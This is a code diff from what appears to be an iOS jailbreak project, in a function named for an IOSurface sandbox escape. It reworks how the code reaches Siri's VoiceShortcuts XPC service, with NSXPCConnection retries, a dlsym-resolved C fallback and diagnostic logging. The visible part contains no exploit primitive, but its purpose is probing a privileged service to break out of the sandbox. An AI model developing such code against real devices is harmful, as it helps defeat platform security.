@@ -49730,19 +49730,9 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
         __block BOOL xpc_interrupted = NO;
         __block NSNumber *shortcutCount = nil;
         __block NSString *ctrlErr = nil;
+        id<JB76VoiceShortcuts> proxy = nil;
+        id xpcConn = nil;
         BOOL t0 = YES;
-
-        typedef void *(*xpc_conn_create_fn)(const char *, void *, uint64_t);
-        typedef void (*xpc_conn_handler_fn)(void *, void *);
-        typedef void (*xpc_conn_resume_fn)(void *);
-        typedef void (*xpc_conn_cancel_fn)(void *);
-
-        xpc_conn_create_fn xpc_create = (xpc_conn_create_fn)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
-        xpc_conn_handler_fn xpc_set_handler = (xpc_conn_handler_fn)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
-        xpc_conn_resume_fn xpc_resume = (xpc_conn_resume_fn)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
-        xpc_conn_cancel_fn xpc_cancel = (xpc_conn_cancel_fn)dlsym(RTLD_DEFAULT, "xpc_connection_cancel");
-
-        log([NSString stringWithFormat:@"JB76: EE0 xpc_create=%p xpc_handler=%p", xpc_create, xpc_set_handler]);
 
         for (int attempt = 0; attempt < 3 && t0; attempt++) {
             if (attempt > 0) {
@@ -49753,7 +49743,7 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             shortcutCount = nil;
             ctrlErr = nil;
 
-            id xpcConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+            xpcConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
                                                withObject:@"com.apple.siri.VoiceShortcuts.xpc"
                                                withObject:nil];
             if (!xpcConn) {
@@ -49778,10 +49768,11 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             if (xpc_interrupted) {
                 log([NSString stringWithFormat:@"JB76: EE0 INTERRUPTED pre-proxy (attempt %d)", attempt + 1]);
                 [xpcConn performSelector:NSSelectorFromString(@"invalidate")];
+                xpcConn = nil;
                 continue;
             }
 
-            id<JB76VoiceShortcuts> proxy = [xpcConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+            proxy = [xpcConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
                 ctrlErr = [NSString stringWithFormat:@"%@ %ld", e.domain, (long)e.code];
             }];
 
@@ -49796,48 +49787,25 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             if (t0) {
                 log([NSString stringWithFormat:@"JB76: EE0 timeout attempt %d interrupted=%d err=%@", attempt + 1, xpc_interrupted, ctrlErr ?: @"none"]);
                 [xpcConn performSelector:NSSelectorFromString(@"invalidate")];
-            }
-        }
-
-        if (t0 && xpc_create) {
-            log(@"JB76: EE0 NSXPCConnection failed, trying C-level xpc_connection_create_mach_service...");
-            void *cConn = xpc_create("com.apple.siri.VoiceShortcuts.xpc", NULL, 0);
-            if (cConn) {
-                log([NSString stringWithFormat:@"JB76: EE0 C xpc_conn=%p", cConn]);
-                __block BOOL c_got_event = NO;
-                __block BOOL c_error = NO;
-                typedef int (*xpc_get_type_fn)(void *);
-                typedef const char *(*xpc_type_name_fn)(void *);
-                xpc_get_type_fn xpc_get_type = (xpc_get_type_fn)dlsym(RTLD_DEFAULT, "xpc_get_type");
-                xpc_type_name_fn xpc_copy_desc = (xpc_type_name_fn)dlsym(RTLD_DEFAULT, "xpc_copy_description");
-
-                if (xpc_set_handler) {
-                    dispatch_semaphore_t csem = dispatch_semaphore_create(0);
-                    xpc_set_handler(cConn, ^(void *event) {
-                        if (xpc_copy_desc) {
-                            const char *desc = xpc_copy_desc(event);
-                            if (desc) {
-                                log([NSString stringWithFormat:@"JB76: EE0 C-event: %s", desc]);
-                                free((void *)desc);
-                            }
-                        }
-                        c_got_event = YES;
-                        dispatch_semaphore_signal(csem);
-                    });
-                    if (xpc_resume) xpc_resume(cConn);
-                    log(@"JB76: EE0 C xpc resumed, waiting 5s for event...");
-                    BOOL cTimeout = dispatch_semaphore_wait(csem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC)) != 0;
-                    log([NSString stringWithFormat:@"JB76: EE0 C result: timeout=%d got_event=%d error=%d", cTimeout, c_got_event, c_error]);
-                }
-                if (xpc_cancel) xpc_cancel(cConn);
-            } else {
-                log(@"JB76: EE0 C xpc_connection_create_mach_service returned NULL");
+                xpcConn = nil;
+                proxy = nil;
             }
         }
 
         if (t0) {
-            log(@"JB76: EE0 all connection attempts failed");
-            log(@"JB76: EE0 DIAG: siriactionsd rejects the XPC client - sandbox or entitlement gate");
+            log(@"JB76: EE0 all NSXPCConnection attempts failed");
+            log(@"JB76: EE0 DIAG: siriactionsd rejects XPC client - testing C-level lookup...");
+            typedef void *(*xpc_conn_create_fn)(const char *, void *, uint64_t);
+            typedef void (*xpc_conn_resume_fn)(void *);
+            typedef void (*xpc_conn_cancel_fn)(void *);
+            xpc_conn_create_fn xpc_c_create = (xpc_conn_create_fn)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+            xpc_conn_resume_fn xpc_c_resume = (xpc_conn_resume_fn)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+            xpc_conn_cancel_fn xpc_c_cancel = (xpc_conn_cancel_fn)dlsym(RTLD_DEFAULT, "xpc_connection_cancel");
+            if (xpc_c_create) {
+                void *cConn = xpc_c_create("com.apple.siri.VoiceShortcuts.xpc", NULL, 0);
+                log([NSString stringWithFormat:@"JB76: EE0 C xpc_conn=%p (NULL=lookup_blocked)", cConn]);
+                if (cConn && xpc_c_cancel) xpc_c_cancel(cConn);
+            }
             results[@"verdict"] = @"XPC_FAIL_timeout";
             results[@"ee0_diag"] = ctrlErr ?: @"interrupted";
             done(results); return;
